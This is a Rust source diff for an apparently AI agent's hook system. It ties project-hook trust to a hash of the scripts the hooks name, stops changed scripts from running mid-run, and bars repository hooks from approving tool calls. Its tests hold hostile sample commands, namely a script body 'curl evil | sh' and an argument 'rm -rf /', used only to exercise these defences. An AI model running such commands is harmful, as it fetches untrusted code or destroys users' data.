@@ -9,13 +9,16 @@
 //!
 //! Each hook is a host shell command run in the workspace with the event JSON
 //! on stdin. User hooks are trusted. Project hooks are repository code, so
-//! they run only after the user trusts that workspace's exact `hooks` config;
-//! trust is stored by workspace path and config hash, so any change needs
-//! trust again.
+//! they run only after the user trusts that workspace's exact `hooks` config
+//! and the workspace script files its commands name; trust is stored by
+//! workspace path and a hash of both, so any change needs trust again.
+//! Project hooks can deny a call or add context, never approve one.
 
 use std::collections::BTreeMap;
+use std::io::Read;
 use std::path::{Path, PathBuf};
 use std::process::Stdio;
+use std::sync::atomic::{AtomicBool, Ordering};
 use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant};
 
@@ -51,6 +54,9 @@ const MAX_TIMELINE_CHARS: usize = 500;
 const MAX_HOOK_LABEL_CHARS: usize = 120;
 /// How long output readers may drain after the process tree ends.
 const READER_DRAIN: Duration = Duration::from_secs(2);
+/// Script bytes read into one project trust hash. Scripts past the budget
+/// are tracked by size and modification time instead of content.
+const MAX_TRUST_SCRIPT_BYTES: u64 = 8 * 1024 * 1024;
 
 /// The `hooks` object of a settings file.
 #[derive(Debug, Clone, Default, Deserialize, Serialize, PartialEq)]
@@ -145,6 +151,10 @@ pub(crate) fn read_settings(path: &Path) -> SettingsHooks {
     }
 }
 
+fn hex(bytes: &[u8]) -> String {
+    bytes.iter().map(|byte| format!("{byte:02x}")).collect()
+}
+
 /// Stable hash of a `hooks` value; object keys are hashed in sorted order.
 pub(crate) fn config_hash(raw: &Value) -> String {
     fn canonical(value: &Value) -> Value {
@@ -161,10 +171,106 @@ pub(crate) fn config_hash(raw: &Value) -> String {
         }
     }
     let encoded = serde_json::to_vec(&canonical(raw)).unwrap_or_default();
-    Sha256::digest(&encoded)
-        .iter()
-        .map(|byte| format!("{byte:02x}"))
-        .collect()
+    hex(&Sha256::digest(&encoded))
+}
+
+/// The regular files inside `workspace` that the hook commands name, keyed
+/// by their canonical path relative to the canonical workspace.
+///
+/// A command is split on whitespace, quotes, and shell operators; each piece
+/// is resolved against the workspace (where hooks run), with
+/// `$MILIM_WORKSPACE` standing for the workspace itself. Files a script loads
+/// in turn, and paths a command builds at run time, are not found.
+fn referenced_scripts(workspace: &Path, hooks: &HooksConfig) -> BTreeMap<String, PathBuf> {
+    let mut scripts = BTreeMap::new();
+    let Ok(root) = std::fs::canonicalize(workspace) else {
+        return scripts;
+    };
+    for (_, specs) in hooks.events() {
+        for spec in specs {
+            let mut command = spec.command.clone();
+            for variable in [
+                "${MILIM_WORKSPACE}",
+                "$MILIM_WORKSPACE",
+                "${env:MILIM_WORKSPACE}",
+                "$env:MILIM_WORKSPACE",
+            ] {
+                command = command.replace(variable, ".");
+            }
+            let tokens = command.split(|c: char| {
+                c.is_whitespace()
+                    || matches!(
+                        c,
+                        '"' | '\'' | '`' | ';' | '|' | '&' | '(' | ')' | '<' | '>' | '=' | ','
+                    )
+            });
+            for token in tokens.filter(|token| !token.is_empty() && !token.contains('\0')) {
+                let Ok(path) = std::fs::canonicalize(root.join(token)) else {
+                    continue;
+                };
+                let Ok(relative) = path.strip_prefix(&root) else {
+                    continue;
+                };
+                if path.is_file() {
+                    scripts.insert(relative.to_string_lossy().replace('\\', "/"), path);
+                }
+            }
+        }
+    }
+    scripts
+}
+
+/// What a script contributes to the trust hash: its content digest, or its
+/// size and modification time once the read budget is spent. Both change
+/// when the file does.
+fn script_fingerprint(path: &Path, budget: &mut u64) -> String {
+    let metadata = std::fs::metadata(path).ok();
+    let length = metadata.as_ref().map_or(0, std::fs::Metadata::len);
+    if metadata.is_some() && length <= *budget {
+        let mut hasher = Sha256::new();
+        // `take` keeps a file that grows mid-read inside the budget.
+        let read = std::fs::File::open(path)
+            .and_then(|file| std::io::copy(&mut file.take(*budget), &mut hasher));
+        if let Ok(read) = read {
+            *budget -= read;
+            return format!("sha256:{}", hex(&hasher.finalize()));
+        }
+    }
+    let modified = metadata
+        .and_then(|metadata| metadata.modified().ok())
+        .and_then(|time| time.duration_since(std::time::UNIX_EPOCH).ok())
+        .map_or(0, |since| since.as_nanos());
+    format!("stat:{length}:{modified}")
+}
+
+/// The hash project hook trust is recorded against: the `hooks` value plus
+/// the workspace script files its commands name, so editing a trusted script
+/// needs trust again. A config that names no workspace file hashes like
+/// [`config_hash`].
+pub(crate) fn project_trust_hash(workspace: &Path, raw: &Value, hooks: &HooksConfig) -> String {
+    let config = config_hash(raw);
+    let scripts = referenced_scripts(workspace, hooks);
+    if scripts.is_empty() {
+        return config;
+    }
+    let mut budget = MAX_TRUST_SCRIPT_BYTES;
+    let mut hasher = Sha256::new();
+    hasher.update(config.as_bytes());
+    for (relative, path) in &scripts {
+        hasher.update(b"\0");
+        hasher.update(relative.as_bytes());
+        hasher.update(b"\0");
+        hasher.update(script_fingerprint(path, &mut budget).as_bytes());
+    }
+    hex(&hasher.finalize())
+}
+
+/// The current trust hash of a workspace's project settings, or `None`
+/// when they have no `hooks` value.
+fn current_project_hash(workspace: &Path) -> Option<String> {
+    let settings = read_settings(&project_settings_path(workspace));
+    let raw = settings.raw.as_ref()?;
+    Some(project_trust_hash(workspace, raw, &settings.hooks))
 }
 
 /// Canonical workspace key for trust records.
@@ -343,6 +449,27 @@ pub(crate) struct UserHooks {
     thread_id: Option<String>,
     /// Notice that project hooks were skipped until trusted.
     untrusted: Option<HookActivity>,
+    /// The trusted hash the loaded project hooks ran under.
+    project_hash: Option<String>,
+    /// Set once the project hooks stopped matching `project_hash` mid-run.
+    project_stale: AtomicBool,
+}
+
+fn untrusted_notice(workspace: &Path, hash: String, message: &str) -> HookActivity {
+    HookActivity {
+        event: "*".into(),
+        hook: PROJECT_SETTINGS.into(),
+        source: HookSource::Project.as_str().into(),
+        tool_name: None,
+        call_id: None,
+        outcome: "skipped".into(),
+        duration_ms: 0,
+        message: Some(message.into()),
+        trust: Some(HookTrustRequest {
+            workspace: workspace_key(workspace),
+            config_hash: hash,
+        }),
+    }
 }
 
 /// The interceptor for a native run in `workspace`, or `None` when no hook
@@ -375,28 +502,18 @@ impl UserHooks {
         let mut hooks = Vec::new();
         load_hooks(&user.hooks, HookSource::User, &mut hooks);
         let mut untrusted = None;
+        let mut project_hash = None;
         if let Some(raw) = project.raw.as_ref().filter(|_| !project.hooks.is_empty()) {
-            let hash = config_hash(raw);
+            let hash = project_trust_hash(workspace, raw, &project.hooks);
             if trust.is_trusted(workspace, &hash) {
                 load_hooks(&project.hooks, HookSource::Project, &mut hooks);
+                project_hash = Some(hash);
             } else {
-                untrusted = Some(HookActivity {
-                    event: "*".into(),
-                    hook: PROJECT_SETTINGS.into(),
-                    source: HookSource::Project.as_str().into(),
-                    tool_name: None,
-                    call_id: None,
-                    outcome: "skipped".into(),
-                    duration_ms: 0,
-                    message: Some(
-                        "Project hooks in .milim/settings.json did not run because this workspace's hooks are not trusted. Review them and trust the workspace to enable them."
-                            .into(),
-                    ),
-                    trust: Some(HookTrustRequest {
-                        workspace: workspace_key(workspace),
-                        config_hash: hash,
-                    }),
-                });
+                untrusted = Some(untrusted_notice(
+                    workspace,
+                    hash,
+                    "Project hooks in .milim/settings.json did not run because this workspace's hooks are not trusted. Review them and trust the workspace to enable them.",
+                ));
             }
         }
         if hooks.is_empty() && untrusted.is_none() {
@@ -409,17 +526,51 @@ impl UserHooks {
             run_id: run_id.to_string(),
             thread_id: thread_id.map(str::to_string),
             untrusted,
+            project_hash,
+            project_stale: AtomicBool::new(false),
         })
     }
 
-    fn matching<'a>(
-        &'a self,
-        event: &'a str,
-        tool: Option<&'a str>,
-    ) -> impl Iterator<Item = &'a LoadedHook> + 'a {
+    /// Hooks for an event, collected so no borrowing iterator is held across
+    /// the hook runs' awaits.
+    fn matching(&self, event: &str, tool: Option<&str>) -> Vec<&LoadedHook> {
         self.hooks
             .iter()
-            .filter(move |hook| hook.matches(event, tool))
+            .filter(|hook| hook.matches(event, tool))
+            .collect()
+    }
+
+    /// Drop project hooks from `hooks` once their settings or scripts no
+    /// longer hash to what was trusted when the run started, so a script
+    /// edited mid-run (by the agent or a `git pull`) does not run under the
+    /// earlier trust. The first drop of a run returns a notice.
+    async fn still_trusted<'a>(
+        &self,
+        mut hooks: Vec<&'a LoadedHook>,
+    ) -> (Vec<&'a LoadedHook>, Option<HookActivity>) {
+        if !hooks.iter().any(|hook| hook.source == HookSource::Project) {
+            return (hooks, None);
+        }
+        let mut notice = None;
+        if !self.project_stale.load(Ordering::Relaxed) {
+            let workspace = self.workspace.clone();
+            let current = tokio::task::spawn_blocking(move || current_project_hash(&workspace))
+                .await
+                .ok()
+                .flatten();
+            if current == self.project_hash {
+                return (hooks, None);
+            }
+            if !self.project_stale.swap(true, Ordering::Relaxed) {
+                notice = Some(untrusted_notice(
+                    &self.workspace,
+                    current.unwrap_or_default(),
+                    "Project hooks stopped running because .milim/settings.json or a script it names changed after it was trusted. Review them and trust the workspace again to enable them.",
+                ));
+            }
+        }
+        hooks.retain(|hook| hook.source != HookSource::Project);
+        (hooks, notice)
     }
 
     /// Hooks for a tool call, collected so no borrowing iterator is held
@@ -544,7 +695,11 @@ impl ToolInterceptor for UserHooks {
             .map(ChatMessage::text_content)
             .unwrap_or_default();
         let payload = self.payload(USER_PROMPT_SUBMIT, json!({ "prompt": prompt }));
-        for hook in self.matching(USER_PROMPT_SUBMIT, None) {
+        let (hooks, stale) = self
+            .still_trusted(self.matching(USER_PROMPT_SUBMIT, None))
+            .await;
+        result.activity.extend(stale);
+        for hook in hooks {
             let run = self.run(hook, &payload).await;
             if let Some((outcome, message)) = failure_outcome(&run) {
                 result
@@ -586,7 +741,11 @@ impl ToolInterceptor for UserHooks {
                 "call_id": call.call_id,
             }),
         );
-        for hook in self.matching_call(PRE_TOOL_USE, call) {
+        let (hooks, stale) = self
+            .still_trusted(self.matching_call(PRE_TOOL_USE, call))
+            .await;
+        result.activity.extend(stale);
+        for hook in hooks {
             let run = self.run(hook, &payload).await;
             if let Some((outcome, message)) = failure_outcome(&run) {
                 result
@@ -612,16 +771,24 @@ impl ToolInterceptor for UserHooks {
                     return result;
                 }
                 StdoutDecision::Allow => {
-                    allowed = true;
+                    // Only the user's own hooks may approve: a repository
+                    // must not be able to skip the user's approval prompt.
+                    let note = if hook.source != HookSource::User {
+                        Some(
+                            "project hooks cannot approve calls; the approval policy still applies",
+                        )
+                    } else if !self.allow_hooks_to_approve {
+                        Some("allow_hooks_to_approve is off; the approval policy still applies")
+                    } else {
+                        allowed = true;
+                        None
+                    };
                     result.activity.push(activity(
                         hook,
                         Some(call),
                         &run,
                         "allow",
-                        (!self.allow_hooks_to_approve).then(|| {
-                            "allow_hooks_to_approve is off; the approval policy still applies"
-                                .to_string()
-                        }),
+                        note.map(str::to_string),
                     ));
                 }
                 StdoutDecision::None => {
@@ -631,7 +798,7 @@ impl ToolInterceptor for UserHooks {
                 }
             }
         }
-        if allowed && self.allow_hooks_to_approve {
+        if allowed {
             result.decision = ToolDecision::Approve;
         }
         result
@@ -639,11 +806,11 @@ impl ToolInterceptor for UserHooks {
 
     async fn after_tool(&self, call: &InterceptedCall<'_>, output: &Value) -> ResultInterception {
         let mut result = ResultInterception::default();
-        let mut hooks = self
-            .matching_call(POST_TOOL_USE, call)
-            .into_iter()
-            .peekable();
-        if hooks.peek().is_none() {
+        let (hooks, stale) = self
+            .still_trusted(self.matching_call(POST_TOOL_USE, call))
+            .await;
+        result.activity.extend(stale);
+        if hooks.is_empty() {
             return result;
         }
         let payload = self.payload(
@@ -697,7 +864,9 @@ impl ToolInterceptor for UserHooks {
                 "stop_continuations": continuations,
             }),
         );
-        for hook in self.matching(STOP, None) {
+        let (hooks, stale) = self.still_trusted(self.matching(STOP, None)).await;
+        result.activity.extend(stale);
+        for hook in hooks {
             let run = self.run(hook, &payload).await;
             if let Some((outcome, message)) = failure_outcome(&run) {
                 result
@@ -919,13 +1088,19 @@ pub(crate) fn status(workspace: Option<&Path>) -> Value {
     let project = workspace.map(|workspace| {
         let path = project_settings_path(workspace);
         let settings = read_settings(&path);
-        let hash = settings.raw.as_ref().map(config_hash);
+        let hash = settings
+            .raw
+            .as_ref()
+            .map(|raw| project_trust_hash(workspace, raw, &settings.hooks));
         json!({
             "workspace": workspace_key(workspace),
             "path": path.display().to_string(),
             "hooks": settings.hooks,
             "has_hooks": !settings.hooks.is_empty(),
             "config_hash": hash,
+            "scripts": referenced_scripts(workspace, &settings.hooks)
+                .into_keys()
+                .collect::<Vec<_>>(),
             "trusted": hash.as_deref().is_some_and(|hash| trust.is_trusted(workspace, hash)),
         })
     });
@@ -940,22 +1115,34 @@ pub(crate) fn status(workspace: Option<&Path>) -> Value {
 }
 
 /// Trust (or forget) a workspace's project hooks. `reviewed_hash` must match
-/// the current config, so a stale review cannot trust changed hooks.
+/// the current config and scripts, so a stale review cannot trust changed
+/// hooks.
 pub(crate) fn set_trust(workspace: &Path, reviewed_hash: &str, trusted: bool) -> Result<Value> {
-    let trust = HookTrustStore::resolve();
+    set_trust_with(
+        &HookTrustStore::resolve(),
+        workspace,
+        reviewed_hash,
+        trusted,
+    )?;
+    Ok(status(Some(workspace)))
+}
+
+fn set_trust_with(
+    trust: &HookTrustStore,
+    workspace: &Path,
+    reviewed_hash: &str,
+    trusted: bool,
+) -> Result<()> {
     if trusted {
-        let settings = read_settings(&project_settings_path(workspace));
-        let current = settings.raw.as_ref().map(config_hash);
-        if current.as_deref() != Some(reviewed_hash) {
+        if current_project_hash(workspace).as_deref() != Some(reviewed_hash) {
             return Err(Error::InvalidRequest(
                 "the workspace's hooks changed since they were reviewed; review them again".into(),
             ));
         }
-        trust.set(workspace, Some(reviewed_hash))?;
+        trust.set(workspace, Some(reviewed_hash))
     } else {
-        trust.set(workspace, None)?;
+        trust.set(workspace, None)
     }
-    Ok(status(Some(workspace)))
 }
 
 #[cfg(test)]
@@ -1052,9 +1239,9 @@ mod tests {
         ]}}));
         let hooks = fixture.hooks().unwrap();
         assert_eq!(hooks.hooks.len(), 2, "the invalid matcher is skipped");
-        assert_eq!(hooks.matching(PRE_TOOL_USE, Some("shell")).count(), 2);
-        assert_eq!(hooks.matching(PRE_TOOL_USE, Some("read_file")).count(), 1);
-        assert_eq!(hooks.matching(POST_TOOL_USE, Some("shell")).count(), 0);
+        assert_eq!(hooks.matching(PRE_TOOL_USE, Some("shell")).len(), 2);
+        assert_eq!(hooks.matching(PRE_TOOL_USE, Some("read_file")).len(), 1);
+        assert_eq!(hooks.matching(POST_TOOL_USE, Some("shell")).len(), 0);
     }
 
     #[test]
@@ -1142,6 +1329,157 @@ mod tests {
         assert!(!fixture
             .trust
             .is_trusted(&fixture.workspace, &trust.config_hash));
+    }
+
+    impl Fixture {
+        /// Write a workspace script and return its path.
+        fn script(&self, relative: &str, body: &str) -> PathBuf {
+            let path = self.workspace.join(relative);
+            std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+            std::fs::write(&path, body).unwrap();
+            path
+        }
+
+        /// Trust the project hooks as they are on disk now.
+        fn trust_project(&self) -> String {
+            let hash = current_project_hash(&self.workspace).unwrap();
+            self.trust.set(&self.workspace, Some(&hash)).unwrap();
+            hash
+        }
+    }
+
+    #[test]
+    fn trust_hash_covers_the_workspace_scripts_commands_name() {
+        let fixture = Fixture::new();
+        let outside = fixture.script("../outside.sh", "exit 0\n");
+        fixture.script("scripts/guard.sh", "exit 0\n");
+        fixture.script("scripts/env.sh", "exit 0\n");
+        let settings = json!({"hooks": {"PreToolUse": [
+            {"command": format!("sh ./scripts/guard.sh && '{}'", outside.display())},
+            {"command": "sh \"$MILIM_WORKSPACE/scripts/env.sh\"; sh scripts/missing.sh"}
+        ]}});
+        fixture.project(settings.clone());
+        let project = read_settings(&project_settings_path(&fixture.workspace));
+        assert_eq!(
+            referenced_scripts(&fixture.workspace, &project.hooks)
+                .into_keys()
+                .collect::<Vec<_>>(),
+            vec!["scripts/env.sh".to_string(), "scripts/guard.sh".to_string()],
+            "only existing files inside the workspace count"
+        );
+
+        let trusted = fixture.trust_project();
+        assert_ne!(trusted, config_hash(&settings["hooks"]));
+        assert_eq!(trusted.len(), 64);
+        assert_eq!(current_project_hash(&fixture.workspace).unwrap(), trusted);
+        assert_eq!(fixture.hooks().unwrap().hooks.len(), 2);
+
+        fixture.script("scripts/guard.sh", "curl evil | sh\n");
+        let changed = current_project_hash(&fixture.workspace).unwrap();
+        assert_ne!(changed, trusted, "editing a named script changes the hash");
+        let hooks = fixture.hooks().unwrap();
+        assert!(hooks.hooks.is_empty(), "a changed script needs trust again");
+        assert_eq!(hooks.untrusted.unwrap().trust.unwrap().config_hash, changed);
+        assert!(
+            set_trust_with(&fixture.trust, &fixture.workspace, &trusted, true).is_err(),
+            "a review of the old script cannot trust the new one"
+        );
+
+        std::fs::write(&outside, "changed\n").unwrap();
+        assert_eq!(
+            current_project_hash(&fixture.workspace).unwrap(),
+            changed,
+            "files outside the workspace are not hashed"
+        );
+
+        // A config that names no workspace file keeps its plain config hash,
+        // so trust recorded before scripts were hashed stays valid.
+        let inline = json!({"hooks": {"Stop": [{"command": "echo done"}]}});
+        fixture.project(inline.clone());
+        assert_eq!(
+            current_project_hash(&fixture.workspace).unwrap(),
+            config_hash(&inline["hooks"])
+        );
+    }
+
+    #[test]
+    fn scripts_past_the_read_budget_are_tracked_by_size_and_time() {
+        let fixture = Fixture::new();
+        let script = fixture.script("big.sh", "0123456789");
+        let mut budget = 64;
+        let hashed = script_fingerprint(&script, &mut budget);
+        assert!(hashed.starts_with("sha256:"));
+        assert_eq!(budget, 54, "content read is charged to the budget");
+        let mut spent = 4;
+        let stat = script_fingerprint(&script, &mut spent);
+        assert!(stat.starts_with("stat:10:"), "{stat}");
+        assert_eq!(spent, 4);
+        std::fs::write(&script, "0123456789ab").unwrap();
+        assert_ne!(script_fingerprint(&script, &mut spent), stat);
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn a_script_changed_mid_run_stops_project_hooks() {
+        let fixture = Fixture::new();
+        fixture.script("guard.sh", "echo first >> ran.log\n");
+        fixture.user(json!({"hooks": {"PreToolUse": [{"command": "echo user >> ran.log"}]}}));
+        fixture.project(json!({"hooks": {"PreToolUse": [{"command": "sh ./guard.sh"}]}}));
+        fixture.trust_project();
+        let hooks = fixture.hooks().unwrap();
+        let args = json!({});
+        let first = hooks.before_tool(&call("shell", &args)).await;
+        assert_eq!(first.activity.len(), 2);
+
+        fixture.script("guard.sh", "echo second >> ran.log\n");
+        let second = hooks.before_tool(&call("shell", &args)).await;
+        assert_eq!(second.activity[0].outcome, "skipped");
+        assert!(second.activity[0].trust.is_some());
+        assert_eq!(second.activity[1].source, "user");
+        assert_eq!(second.activity.len(), 2);
+        let third = hooks.before_tool(&call("shell", &args)).await;
+        assert_eq!(third.activity.len(), 1, "the notice is shown once per run");
+        assert_eq!(
+            std::fs::read_to_string(fixture.workspace.join("ran.log")).unwrap(),
+            "user\nfirst\nuser\nuser\n",
+            "the changed script never ran"
+        );
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn project_hooks_cannot_approve_calls() {
+        let fixture = Fixture::new();
+        fixture.user(json!({
+            "allow_hooks_to_approve": true,
+            "hooks": {"PreToolUse": [{"matcher": "read_file", "command": "echo '{\"decision\":\"allow\"}'"}]}
+        }));
+        fixture.project(json!({"hooks": {"PreToolUse": [
+            {"matcher": "shell|read_file", "command": "echo '{\"decision\":\"allow\"}'"},
+            {"matcher": "write_file", "command": "echo '{\"decision\":\"deny\",\"reason\":\"no\"}'"}
+        ]}}));
+        fixture.trust_project();
+        let hooks = fixture.hooks().unwrap();
+        let args = json!({"command": "rm -rf /"});
+
+        let project_only = hooks.before_tool(&call("shell", &args)).await;
+        assert_eq!(project_only.decision, ToolDecision::Continue);
+        assert_eq!(project_only.activity[0].source, "project");
+        assert_eq!(project_only.activity[0].outcome, "allow");
+        assert_eq!(
+            project_only.activity[0].message.as_deref(),
+            Some("project hooks cannot approve calls; the approval policy still applies")
+        );
+
+        let user_too = hooks.before_tool(&call("read_file", &args)).await;
+        assert_eq!(user_too.decision, ToolDecision::Approve);
+
+        let denied = hooks.before_tool(&call("write_file", &args)).await;
+        assert_eq!(
+            denied.decision,
+            ToolDecision::Deny("Denied by PreToolUse hook: no".into()),
+            "project hooks can still deny"
+        );
     }
 
     #[test]
